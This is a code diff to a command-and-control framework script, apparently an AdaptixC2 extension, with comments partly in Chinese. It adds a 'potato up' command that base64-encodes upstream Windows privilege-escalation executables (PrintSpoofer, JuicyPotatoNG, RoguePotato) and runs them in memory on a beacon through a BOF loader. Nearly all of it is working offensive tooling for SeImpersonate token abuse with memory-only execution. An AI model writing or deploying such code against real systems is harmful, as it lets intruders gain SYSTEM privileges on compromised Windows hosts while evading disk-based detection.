@@ -84,8 +84,27 @@ _c_dcom.setPreHook(function (id, cmdline, parsed_json) {
     runTail(id, cmdline, 4, "", "Task: potato dcom (BOF)");
 });
 
+// ---------- 上游原生 EXE 内存执行（PrintSpoofer.exe / JuicyPotatoNG.exe / RoguePotato.exe）----------
+// 目录约定：bin/upstream/<name>.<arch>.exe   （<arch> = x64 / x86，由 ax.arch(id) 选）
+var _c_up = ax.create_command("up", "Run an upstream potato EXE in memory (native PE)", "potato up PrintSpoofer -i");
+_c_up.addArgString("exe", true);
+_c_up.addArgString("args", false);
+_c_up.setPreHook(function (id, cmdline, parsed_json) {
+    var name = parsed_json["exe"];
+    var args = parsed_json["args"] || "";
+    var path = kitDir() + "bin/upstream/" + name + "." + ax.arch(id) + ".exe";
+    if (!ax.file_exists(path)) {
+        ax.console_message(id, "missing upstream binary: " + path, "error");
+        return;
+    }
+    var b64 = ax.encode_file("base64", path);
+    var p = ax.bof_pack("bytes,wstr", [b64, args]);
+    var bof = kitDir() + "bin/pe_run." + ax.arch(id) + ".o";
+    ax.execute_alias(id, cmdline, 'execute bof "' + bof + '" ' + p, "Task: potato up " + name + " (in-memory)");
+});
+
 var cmd_potato = ax.create_command("potato", "SeImpersonate potato family (memory-only BOF)");
-cmd_potato.addSubCommands([_c_selftest, _c_token, _c_run, _c_efs, _c_dcom]);
+cmd_potato.addSubCommands([_c_selftest, _c_token, _c_run, _c_efs, _c_up, _c_dcom]);
 
 var group_potato = ax.create_commands_group("potato-kit", [cmd_potato]);
 ax.register_commands_group(group_potato, ["beacon"], ["windows"], []);
